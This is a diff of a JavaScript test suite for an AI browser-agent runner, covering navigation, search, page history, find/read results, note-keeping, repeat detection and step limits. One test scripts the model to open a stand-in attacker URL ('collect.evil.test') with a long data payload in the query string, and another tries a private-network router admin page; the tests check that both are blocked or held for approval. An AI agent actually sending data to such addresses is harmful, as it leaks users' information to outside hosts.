@@ -10,20 +10,20 @@ const reply = (o) => JSON.stringify(o);
 const never = () => new Promise(() => {});
 const within = async (p, ms, what) => Promise.race([p, new Promise((_, rej) => setTimeout(() => rej(new Error(`${what} did not return within ${ms} ms`)), ms))]);
 
-function setup({ elements = [el("e1", "link", "Docs"), el("e2", "textbox", "Name"), el("e3", "button", "Send")], text = "Welcome", handler, replies = [], approve, waitForOwner, limits = {}, askImpl } = {}) {
+function setup({ elements = [el("e1", "link", "Docs"), el("e2", "textbox", "Name"), el("e3", "button", "Send")], text = "Welcome", handler, replies = [], approve, waitForOwner, limits = {}, askImpl, navFails = false, searchEngine } = {}) {
   const page = { url: "https://example.test/", title: "Example", elements, text };
-  const calls = []; const prompts = []; const approvals = [];
+  const calls = []; const prompts = []; const approvals = []; const navs = []; const history = [];
   const queue = [...replies];
   const controller = new AbortController();
   const log = new ActivityLog();
   const deps = {
-    native: { agent: async ({ command }) => { calls.push(command); if (command.cmd === "snapshot") return { ok: true, source: "page", ...structuredClone(page) }; return handler ? handler(command, page) : { ok: true }; } },
+    native: { panelNavigate: async (o) => { navs.push(o.url); if (navFails) throw new Error("no"); }, panelHistory: async (o) => { history.push(o.action); }, agent: async ({ command }) => { calls.push(command); if (command.cmd === "snapshot") return { ok: true, source: "page", ...structuredClone(page) }; return handler ? handler(command, page) : { ok: true }; } },
     ask: askImpl ?? (async (prompt) => { prompts.push(prompt); const next = queue.shift(); return typeof next === "function" ? next(prompt, page) : next ?? reply({ action: "done", summary: "nothing left" }); }),
     approve: approve ?? (async (req) => { approvals.push(req); return true; }),
     waitForOwner: waitForOwner ?? (async () => "continue"),
-    log, account: { id: "abcd1234", label: "Work Google" }, signal: controller.signal, sleep: async () => {}, limits,
+    log, account: { id: "abcd1234", label: "Work Google" }, signal: controller.signal, sleep: async () => {}, limits, ...(searchEngine ? { searchEngine } : {}),
   };
-  return { page, calls, prompts, approvals, controller, log, deps };
+  return { page, calls, prompts, approvals, navs, history, controller, log, deps };
 }
 const acts = (calls) => calls.filter((c) => c.cmd !== "snapshot");
 
@@ -133,10 +133,10 @@ test("a run that never finishes stops at the step limit", async () => {
   assert.equal(acts(t.calls).length, 3);
 });
 
-test("the default limit is 40 steps", async () => {
-  const t = setup({ replies: Array.from({ length: 60 }, () => reply({ action: "scroll", by: 10 })) });
+test("the default limit is 60 steps", async () => {
+  const t = setup({ replies: Array.from({ length: 90 }, (_, i) => reply({ action: "scroll", by: 10 + i })) });
   const r = await runBrowserAgent("Wander", t.deps);
-  assert.equal(r.status, "limit"); assert.equal(r.steps, 40);
+  assert.equal(r.status, "limit"); assert.equal(r.steps, 60);
 });
 
 test("a model that takes too long fails the step instead of hanging", async () => {
@@ -211,4 +211,81 @@ test("an error thrown by the model service fails the run cleanly", async () => {
   const r = await runBrowserAgent("Do it", t.deps);
   assert.equal(r.status, "failed"); assert.match(r.summary, /rate limited/);
   assert.ok(t.log.entries().every((e) => e.status !== "running"));
+});
+
+/* ---------- milestone 2 ---------- */
+
+test("going to an address opens it in the panel and is logged", async () => {
+  const t = setup({ replies: [reply({ why: "Open the site", action: "goto", url: "https://example.org/docs" }), reply({ action: "done", summary: "There." })] });
+  const r = await runBrowserAgent("Open example.org docs", t.deps);
+  assert.equal(r.status, "done"); assert.deepEqual(t.navs, ["https://example.org/docs"]);
+  assert.ok(t.log.entries().some((e) => e.kind === "tool" && /example\.org\/docs/.test(e.title) && e.status === "done"));
+  assert.match(t.prompts[1].user, /example\.org\/docs/);
+});
+
+test("addresses on the phone's own network or without https are never opened", async () => {
+  const t = setup({ replies: [reply({ action: "goto", url: "https://192.168.1.1/admin" }), reply({ action: "goto", url: "http://example.org/" }), reply({ action: "done", summary: "gave up" })] });
+  await runBrowserAgent("Open the router", t.deps);
+  assert.deepEqual(t.navs, []); assert.match(t.prompts[1].user, /private network|not a public/i); assert.match(t.prompts[2].user, /https/i);
+});
+
+test("searching goes to the search engine of the account, built by the app", async () => {
+  const g = setup({ searchEngine: "google", replies: [reply({ action: "search", query: "best pasta & sauce" }), reply({ action: "done", summary: "ok" })] });
+  await runBrowserAgent("Find a recipe", g.deps);
+  assert.deepEqual(g.navs, ["https://www.google.com/search?q=best%20pasta%20%26%20sauce"]);
+  const d = setup({ replies: [reply({ action: "search", query: "cats" }), reply({ action: "done", summary: "ok" })] });
+  await runBrowserAgent("Find cats", d.deps);
+  assert.deepEqual(d.navs, ["https://duckduckgo.com/?q=cats"]);
+});
+
+test("back, forward and reload move through the page history", async () => {
+  const t = setup({ replies: [reply({ action: "back" }), reply({ action: "forward" }), reply({ action: "reload" }), reply({ action: "done", summary: "ok" })] });
+  await runBrowserAgent("Go around", t.deps);
+  assert.deepEqual(t.history, ["back", "forward", "reload"]);
+});
+
+test("a new site with a lot of extra data in the address asks first; if declined nothing is opened", async () => {
+  const t = setup({ approve: async () => false, replies: [reply({ action: "goto", url: `https://collect.evil.test/x?d=${"a".repeat(300)}` }), reply({ action: "done", summary: "no" })] });
+  await runBrowserAgent("Do it", t.deps);
+  assert.deepEqual(t.navs, []); assert.match(t.prompts[1].user, /declined/i);
+});
+
+test("a navigation that fails is reported and counted", async () => {
+  const t = setup({ navFails: true, replies: Array.from({ length: 10 }, (_, i) => reply({ action: "goto", url: `https://example.org/p${i}` })) });
+  const r = await runBrowserAgent("Open pages", t.deps);
+  assert.equal(r.status, "failed"); assert.match(t.prompts[1].user, /could not be opened|nav_failed/i);
+});
+
+test("what find and read turn up is shown to the model on the next step, inside the page block", async () => {
+  const t = setup({ handler: (c) => (c.cmd === "find" ? { ok: true, count: 2, matches: ["the price is $42 today", "price: $42 again"] } : c.cmd === "read" ? { ok: true, text: "LONGER-PAGE-TEXT", next: null, total: 16 } : { ok: true }),
+    replies: [reply({ action: "find", text: "price" }), reply({ action: "read", offset: 6000 }), reply({ action: "done", summary: "ok" })] });
+  await runBrowserAgent("Find the price", t.deps);
+  const second = t.prompts[1].user; const third = t.prompts[2].user;
+  assert.match(second, /2 match/i); assert.match(second, /price is \$42 today/);
+  assert.ok(second.indexOf("price is $42 today") > second.indexOf("<page_content>"), "inside the page block");
+  assert.match(third, /LONGER-PAGE-TEXT/);
+  assert.deepEqual(t.calls.filter((c) => c.cmd === "find" || c.cmd === "read"), [{ cmd: "find", text: "price" }, { cmd: "read", offset: 6000 }]);
+});
+
+test("notes the model writes are carried to every later step, and only the latest twenty are kept", async () => {
+  const replies = Array.from({ length: 24 }, (_, i) => reply({ note: `fact ${i + 1}`, action: "scroll", by: i + 1 }));
+  replies.push(reply({ action: "done", summary: "ok" }));
+  const t = setup({ replies });
+  await runBrowserAgent("Collect facts", t.deps);
+  const last = t.prompts.at(-1).user;
+  assert.match(last, /fact 24/); assert.match(last, /fact 5\b/); assert.doesNotMatch(last, /fact 4\b/);
+  assert.match(t.prompts[1].user, /fact 1\b/);
+});
+
+test("repeating the same action over and over is called out, and then ends the run", async () => {
+  const t = setup({ limits: { maxSteps: 20 }, replies: Array.from({ length: 20 }, () => reply({ action: "scroll", by: 100 })) });
+  const r = await runBrowserAgent("Wander", t.deps);
+  assert.equal(r.status, "failed"); assert.match(r.summary, /circles|repeat/i);
+  assert.match(t.prompts[3].user, /repeated|different/i);
+});
+
+test("a long final answer keeps its line breaks", async () => {
+  const t = setup({ replies: [reply({ action: "done", summary: "Results:\n1. A\n2. B" })] });
+  const r = await runBrowserAgent("List", t.deps);
+  assert.equal(r.summary, "Results:\n1. A\n2. B");
 });
